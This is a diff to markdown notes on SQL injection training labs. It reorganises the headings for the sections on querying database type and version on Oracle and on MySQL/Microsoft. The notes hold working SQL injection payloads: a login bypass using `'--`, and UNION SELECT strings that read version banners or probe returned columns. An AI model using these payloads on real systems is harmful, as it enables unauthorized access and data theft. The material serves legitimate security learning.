@@ -20,19 +20,20 @@ Login as `administrator`
 In order to inject `'--` to `username` parameter. Intercept and modify `csrf=qMlesLmPKt4BqoYVnLtS2vKbAr9JCprH&username=administrator'--&password=123`
 
 
-## Lab 3: SQL injection attack, querying the Database type and version
+## Lab 3: SQL injection attack, querying the Database type and version on Oracle
 
 Add in `URL`:
-#### Oracle:
-```
+```SQL
 '+UNION+SELECT+BANNER,+NULL+FROM+v$version--
 ```
-#### MySQL and Microsoft:
-```
+
+## Lab: SQL injection attack, querying the database type and version on MySQL and Microsoft
+Add in `URL`:
+```SQL
 '+UNION+SELECT+@@version,+NULL#
 ```
 
-## Lab 4: listing the Database contents on non-Oracle DB
+## Lab 5: listing the Database contents on non-Oracle DB
 Use `UNION` attack to retrieve data from other tables.
 ### Steps:
 1. `'+UNION+SELECT+'abc','def'--` to see if `abc`, `def` are part of the returned data.
